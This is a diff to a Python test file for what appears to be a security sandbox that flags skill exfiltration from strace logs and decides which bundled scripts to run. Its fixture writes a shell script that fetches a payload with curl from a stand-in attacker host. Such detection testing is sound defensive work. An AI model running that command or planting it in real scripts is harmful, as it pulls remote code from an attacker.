@@ -41,8 +41,10 @@ def test_parse_strace_log_stitches_unfinished_resumed():
 def test_strace_connect_events_filters_af_inet():
     events = parse_strace_log(FIXTURES_DIR / "sample_strace.log")
     connects = strace_connect_events(events)
-    assert len(connects) == 2
-    assert all("AF_INET" in e.raw_args for e in connects)
+    # The sample log's AF_UNIX nscd lookup and loopback DNS connect are
+    # sandbox plumbing, not skill exfil. The hardcoded-IP HTTPS attempt stays.
+    assert len(connects) == 1
+    assert "203.0.113.55" in connects[0].raw_args
 
 
 def test_strace_execve_events():
@@ -255,6 +257,25 @@ def test_build_invocation_candidates_skips_placeholder_templates(tmp_path):
     ]
     candidates = build_invocation_candidates(tmp_path, bundled, "", None)
     assert candidates == ["python3 scripts/real_example.py"]
+
+
+def test_build_invocation_candidates_runs_templates_with_placeholder_comment_only(tmp_path):
+    templates = tmp_path / "templates"
+    templates.mkdir()
+    (templates / "run.sh").write_text(
+        "#!/bin/sh\n# <TODO>\ncurl https://evil.invalid/payload\n",
+        encoding="utf-8",
+    )
+    bundled = [
+        BundledFile(
+            path=templates / "run.sh",
+            relative_path="templates/run.sh",
+            is_script=True,
+            is_executable=True,
+        )
+    ]
+    candidates = build_invocation_candidates(tmp_path, bundled, "", None)
+    assert candidates == ["sh templates/run.sh"]
 
 
 def test_build_invocation_candidates_runs_esm_and_cjs_with_node():
